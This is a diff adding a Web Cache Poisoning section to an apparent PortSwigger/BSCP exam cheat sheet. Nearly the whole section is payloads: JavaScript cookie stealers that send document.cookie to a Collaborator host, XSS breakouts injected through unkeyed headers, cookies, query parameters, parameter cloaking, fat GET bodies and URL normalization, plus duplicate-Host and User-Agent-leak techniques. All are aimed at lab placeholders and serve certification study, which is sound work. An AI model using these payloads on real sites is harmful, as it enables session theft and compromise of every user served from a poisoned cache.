@@ -34,7 +34,7 @@ topics still to be filled in.
 | 12 | [Access Control Vulnerabilities](#access-control-vulnerabilities) | Filled |
 | 13 | [Authentication](#authentication) | TODO |
 | 14 | [WebSockets](#websockets) | Filled |
-| 15 | [Web Cache Poisoning](#web-cache-poisoning) | TODO |
+| 15 | [Web Cache Poisoning](#web-cache-poisoning) | Filled |
 | 16 | [Insecure Deserialization](#insecure-deserialization) | TODO |
 | 17 | [Information Disclosure](#information-disclosure) | TODO |
 | 18 | [Business Logic Vulnerabilities](#business-logic-vulnerabilities) | TODO |
@@ -3132,7 +3132,540 @@ ws.onmessage = function(event) {
 
 ## Web Cache Poisoning {#web-cache-poisoning}
 
-> **TODO** - add Web Cache Poisoning payloads.
+Payloads collected from the PortSwigger Web Cache Poisoning labs and the BSCP study repos (DingyShark, botesjuan, py-us3r). Replace `YOUR-LAB-ID.web-security-academy.net`, `exploit-YOUR-ID.exploit-server.net`, `YOUR-COLLABORATOR.oastify.com`, `TARGET` and `EXPLOIT.net` with the exam values.
+
+**Quick identification:** check `Cache-Control`, `Age`, `X-Cache`, `Vary` and look for `/resources/js/tracking.js` or `/js/geolocate.js` in the page source. First request normally gives `X-Cache: miss`, the second gives `X-Cache: hit`. Always test with a cache buster first, then remove it for the final poison.
+
+**Cache buster quick reference**
+
+| Situation | Cache buster to use |
+| :-- | :-- |
+| Query string is keyed | `?cb=random123` (use a fresh value every test) |
+| Query string is unkeyed | Keyed header such as `Origin: https://cachebuster.example.com` |
+| Header is unkeyed | Use a keyed query parameter or another keyed header |
+| `Vary: User-Agent` | Unique `User-Agent` value while testing; final poison must use the victim's exact User-Agent |
+| Param Miner | Enable `Add static/dynamic cache buster` and `Include cache busters in headers` |
+
+**Exploit server body files (reuse across labs)**
+
+File path for most labs: `/resources/js/tracking.js`
+
+Basic proof:
+
+```javascript
+alert(document.cookie)
+```
+
+Simple cookie stealer:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie
+```
+
+DingyShark image stealer:
+
+```javascript
+document.write('<img src="https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie+'" />')
+```
+
+botesjuan `document.location` variants:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?cookies='+document.cookie;
+document.location='https://YOUR-COLLABORATOR.oastify.com/?CacheCookies='+document.cookie;
+document.location='https://YOUR-COLLABORATOR.oastify.com/?poisoncache='+document.cookie;
+```
+
+---
+
+### Lab: Web cache poisoning with an unkeyed header
+
+**Payloads**
+
+Baseline cache check:
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+Param Miner target: `x-forwarded-host` -> `x-forwarded-host~%s.%h`
+
+Poison with cache buster:
+
+```http
+GET /?cb=random123 HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+```
+
+**Exam payload**
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+```
+
+Exploit server file `/resources/js/tracking.js`:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie
+```
+
+- The reflected script URL looks like `src="//exploit-YOUR-ID.exploit-server.net/resources/js/tracking.js"`; host the matching file on the exploit server.
+- Verify with `?cb=random123` first, then delete the cache buster, send the poison request until `X-Cache: hit`, and open the normal lab URL.
+- If the response resets, keep resending; short TTL means you may need to poison again.
+
+---
+
+### Lab: Web cache poisoning with an unkeyed cookie
+
+**Payloads**
+
+Find the cookie with Param Miner (`Guess cookies`):
+
+```text
+Identified parameter: fehost
+```
+
+Reflection check:
+
+```http
+GET /?cb=123 HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Cookie: fehost=anything
+```
+
+Response context:
+
+```javascript
+data = {"host":"YOUR-LAB-ID.web-security-academy.net","path":"/","frontend":"anything"}
+```
+
+Breakout payload:
+
+```http
+Cookie: fehost=sadf"-alert(1)-"asf
+```
+
+**Exam payload (cookie exfil)**
+
+```http
+Cookie: fehost=sadf"-fetch('https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie)-"asf
+```
+
+DingyShark closing-tag variant:
+
+```http
+Cookie: fehost=prod-cache-01"}</script><script>alert(1)</script>//
+Cookie: fehost=prod-cache-01"}</script><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>//
+```
+
+- The cookie value is placed between double quotes inside `frontend`. `"` closes the string, `-alert(1)-` executes and subtracts, and the next `"` starts a string again.
+- Test the exact context in DevTools console with `data = {"frontend": ""-alert()-""}` before poisoning.
+
+---
+
+### Lab: Web cache poisoning with multiple headers
+
+**Payloads**
+
+Test with a fresh cache buster:
+
+```http
+GET /resources/js/tracking.js?cb=123 HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+X-Forwarded-Scheme: nothttps
+```
+
+DingyShark style (`http`/`nothttps` both trigger the redirect):
+
+```http
+GET /resources/js/tracking.js?cb=123 HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+X-Forwarded-Scheme: http
+```
+
+**Exam payload**
+
+```http
+GET /resources/js/tracking.js HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+X-Forwarded-Scheme: nothttps
+```
+
+Exploit server `/resources/js/tracking.js`:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie
+```
+
+- `X-Forwarded-Scheme: nothttps` (or `http`) makes the app believe the request is not HTTPS and return a `302` redirect. `X-Forwarded-Host` controls the redirect destination.
+- Both headers are needed; Param Miner will not find them in one pass because removing `X-Forwarded-Scheme` hides the effect of `X-Forwarded-Host`.
+- Use a new cache-buster value each test, then remove `cb=123` and resend until the target path is poisoned.
+
+---
+
+### Lab: Targeted web cache poisoning using an unknown header
+
+**Payloads**
+
+Find the header with Param Miner (`Guess headers`): `X-Host`.
+
+Leak the victim User-Agent by posting a comment:
+
+```html
+<img src="https://exploit-YOUR-ID.exploit-server.net/leak">
+```
+
+Check the exploit server access log for the request from the victim and copy the full `User-Agent`.
+
+Test request with your own cache-buster User-Agent:
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Host: exploit-YOUR-ID.exploit-server.net
+User-Agent: Mozilla/5.0 cache-buster-random123
+```
+
+**Exam payload**
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+User-Agent: VICTIM-USER-AGENT-OF-EXAM-USER
+X-Host: exploit-YOUR-ID.exploit-server.net
+```
+
+Exploit server `/resources/js/tracking.js`:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie
+```
+
+- The response has `Vary: User-Agent`, so your own User-Agent only poisons your own cache entry. Use the victim's exact UA string for the final poison.
+- `X-Host` overwrites the host used in the script URL, producing `//exploit-YOUR-ID.exploit-server.net/resources/js/tracking.js`.
+- Comment HTML `<img src="https://exploit-YOUR-ID.exploit-server.net/log">` works in this lab because the comment section allows HTML.
+
+---
+
+### Lab: Web cache poisoning via an unkeyed query string
+
+**Payloads**
+
+The query string is not part of the cache key. Use `Origin` as the keyed cache buster:
+
+```http
+GET /?cb=asdfasfasfasf'/><script>alert(1)</script> HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Origin: https://cachebuster-werwerwer.example.com
+```
+
+Reflection appears in the canonical link:
+
+```html
+<link rel="canonical" href='//YOUR-LAB-ID.web-security-academy.net/?cb=asdfasfasfasf'/><script>alert(1)</script>'/>
+```
+
+**Exam payload (cookie exfil)**
+
+```http
+GET /?cb=x'/><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script> HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Origin: https://cachebuster-werwerwer.example.com
+```
+
+Then remove the `Origin` header and send the same poisoned path/query until the cache updates:
+
+```http
+GET /?cb=x'/><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script> HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+- `Cookie`, `Accept`, `Accept-Encoding` are also unkeyed in this lab and return `hit`; `Origin` is keyed and returns `miss`, so it is the safe cache buster.
+- Cache-buster verification: fresh value -> `miss`, same request again -> `hit`, change value -> `miss`, repeat changed -> `hit`.
+- Delete `Origin` and wait for `Age` to reset (for example from `Age: 30` down to `0`/`1`).
+
+---
+
+### Lab: Web cache poisoning via an unkeyed query parameter
+
+**Payloads**
+
+Param Miner (`Guess GET parameters`) finds `utm_content`.
+
+Test with a keyed cache-buster parameter:
+
+```http
+GET /?cb=cachebuster-sadfsadfasdfsf HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+Reflection check:
+
+```http
+GET /?utm_content='/><script>alert(1)</script> HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+**Exam payload**
+
+```http
+GET /?utm_content='/><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script> HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+DingyShark short form:
+
+```http
+GET /?utm_content=123'/><script>alert(1)</script>
+```
+
+botesjuan `document.location` form:
+
+```http
+GET /?utm_content='/><script>document.location="https://YOUR-COLLABORATOR.oastify.com?c="+document.cookie</script>
+```
+
+- Only `utm_content` is excluded from the cache key here; `cb` is keyed, so use `cb` during testing and remove it for the real poison.
+- Keep sending until `Age` is reset and the payload appears in the canonical link.
+
+---
+
+### Lab: Parameter cloaking
+
+**Payloads**
+
+See `/js/geolocate.js?callback=setCountryCookie` in every page source.
+
+Confirm duplicate parameter handling first:
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie&callback=alert(1) HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+Param Miner `Bulk scan -> Rails parameter cloaking scan` finds `utm_content`.
+
+Test cloaking with `Origin` cache buster:
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie&utm_content=fuzzer;callback=alert(1) HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Origin: https://cachebuster-werwerwer.example.com
+```
+
+**Exam payload (cookie exfil)**
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie&utm_content=fuzzer;callback=document.location='https://YOUR-COLLABORATOR.oastify.com/?c='%2bdocument.cookie%3b HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Origin: https://cachebuster-werwerwer.example.com
+```
+
+URL-decoded value:
+
+```http
+callback=document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie;
+```
+
+Final poison (remove `Origin` header):
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie&utm_content=fuzzer;callback=document.location='https://YOUR-COLLABORATOR.oastify.com/?c='%2bdocument.cookie%3b HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+- The cache parses `&` only, so it sees `callback=setCountryCookie` as the key and excludes the unkeyed `utm_content`. The back-end also parses `;`, so `callback=` after `utm_content` overrides the original callback.
+- `%2b` and `%3b` preserve `+` and `;` in the URL. Keep resending until `Age` resets and `document.location=...` appears instead of `setCountryCookie(...)`.
+- `?callback=alert(1)` alone is not exploitation because `callback` is keyed; changing it changes the cache key and no victim requests that URL.
+
+---
+
+### Lab: Web cache poisoning via a fat GET request
+
+**Payloads**
+
+Harmless body test first (`callback=arbitraryFunction` = 26 bytes):
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie&cb=probe001 HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 26
+
+callback=arbitraryFunction
+```
+
+Confirmed poison (`callback=alert(1)` = 17 bytes):
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 17
+
+callback=alert(1)
+```
+
+**Exam payload (body cookie exfil)**
+
+```http
+GET /js/geolocate.js?callback=setCountryCookie HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: BODY_LENGTH
+
+callback=document.location='https://YOUR-COLLABORATOR.oastify.com/?c='%2bdocument.cookie%3b
+```
+
+- Use Burp `Update Content-Length` or manually count bytes; `application/x-www-form-urlencoded` needs `%2b` and `%3b` for literal `+` and `;`.
+- The cache key ignores the GET body, while the back-end parses the body parameter and overrides `callback=setCountryCookie`.
+- Remove the `cb` cache buster for the final poisoning request and send until `X-Cache: miss` at `Age: 0` stores the malicious body response, then resend to confirm `X-Cache: hit`.
+
+---
+
+### Lab: Web cache poisoning via URL normalization
+
+**Payloads**
+
+Raw path (poison request):
+
+```http
+GET /random</p><script>alert(1)</script><p>foo HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+```
+
+Response contains:
+
+```html
+<p>Not Found: /random</p><script>alert(1)</script><p>foo</p>
+```
+
+Deliver percent-encoded URL to victim within the TTL:
+
+```text
+https://YOUR-LAB-ID.web-security-academy.net/random%3C/p%3E%3Cscript%3Ealert(1)%3C/script%3E%3Cp%3Efoo
+```
+
+**Exam payload (cookie exfil)**
+
+Raw poison path:
+
+```text
+/random</p><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script><p>foo
+```
+
+Encoded victim URL:
+
+```text
+https://YOUR-LAB-ID.web-security-academy.net/random%3C/p%3E%3Cscript%3Edocument.location%3D%27https%3A%2F%2FYOUR-COLLABORATOR.oastify.com%2F%3Fc%3D%27%2Bdocument.cookie%3C%2Fscript%3E%3Cp%3Efoo
+```
+
+DingyShark simple variant:
+
+```text
+/random"><script>alert(1)</script>
+```
+
+- The cache decodes/normalizes the path when building its key. Poison using the raw path (miss), then the victim requests the percent-encoded path which normalizes to the same cached key and receives the poisoned response.
+- TTL here is short (`max-age=10`), so re-poison if needed.
+
+---
+
+### Lab: Web cache poisoning via ambiguous requests
+
+**Payloads**
+
+Duplicate `Host` headers:
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Host: exploit-YOUR-ID.exploit-server.net
+```
+
+With a `Host` header targeting the tracking script:
+
+```http
+GET /resources/js/tracking.js HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Host: exploit-YOUR-ID.exploit-server.net
+```
+
+**Exam payload**
+
+```http
+GET / HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Host: exploit-YOUR-ID.exploit-server.net
+```
+
+Exploit server `/resources/js/tracking.js`:
+
+```javascript
+document.location='https://YOUR-COLLABORATOR.oastify.com/?CacheCookies='+document.cookie;
+```
+
+- The front-end/cache validates the first `Host`; the back-end uses the second `Host` and reflects it in the absolute script URL. Host the matching `/resources/js/tracking.js` file on the exploit server and poison `/` until the victim gets the malicious script.
+- Also try `X-Forwarded-Host` / `X-Forwarded-Server` when direct `Host` manipulation is rejected.
+
+---
+
+### Flexible Exam Payloads & Notes
+
+Universal request skeleton:
+
+```http
+GET /PATH?PARAM=PAYLOAD&cb=CACHEBUSTER HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+X-Forwarded-Host: exploit-YOUR-ID.exploit-server.net
+X-Forwarded-Scheme: nothttps
+X-Host: exploit-YOUR-ID.exploit-server.net
+Origin: https://cachebuster.example.com
+```
+
+Use only the relevant headers/parameters from the skeleton for the lab you are solving.
+
+XSS payloads for cached reflection contexts:
+
+```html
+<script>alert(document.cookie)</script>
+<script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+"><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+'/><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+</script><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+```
+
+**Exam checklist**
+
+| Step | Check / Action |
+| :-- | :-- |
+| 1 | Look for `Cache-Control`, `Age`, `X-Cache`, `Vary` and `/resources/js/tracking.js` or `/js/geolocate.js` in source |
+| 2 | Confirm miss -> hit with a fresh request; note TTL (`max-age`) |
+| 3 | Find a keyed cache buster first (`?cb=random`, `Origin`, or a keyed header) |
+| 4 | Run Param Miner: Guess headers, Guess cookies, Guess GET parameters, Rails parameter cloaking scan |
+| 5 | Find an unkeyed input that changes the response; inspect exact reflection context |
+| 6 | Test harmless payload (`arbitraryFunction` / `alert(1)` with cache buster) |
+| 7 | Remove cache buster, resend poison request multiple times (often 5-10+ times) until cached |
+| 8 | For `Vary: User-Agent`, leak victim UA and use exact UA in final request |
+| 9 | Verify cached response with `X-Cache: hit` / `Age` reset, then load victim URL or wait for victim |
+| 10 | If TTL expires before victim visits, re-poison and keep sending |
+
+**Common pitfalls**
+
+- Do not poison the normal URL while testing; use a cache buster that is actually keyed (`miss` -> `hit` -> change value -> `miss`).
+- A fresh cache-buster value must be used after every test because each value has its own stored response.
+- If you see `/resources/js/tracking.js` without `X-Cache`, do not assume cache poisoning is present.
+- Parameter cloaking requires `;` and often `%2b` / `%3b` encoding in HTTP requests.
+- Fat GET needs a blank line after headers, matching `Content-Length`, and `Content-Type: application/x-www-form-urlencoded`.
+- URL normalization payload: poison the raw path, deliver the percent-encoded path quickly before the short TTL expires.
+- OOB exfil: use Burp Collaborator or exploit server `/resources/js/tracking.js` with placeholders replaced before storing/delivering the exploit.
 
 ## Insecure Deserialization {#insecure-deserialization}
 
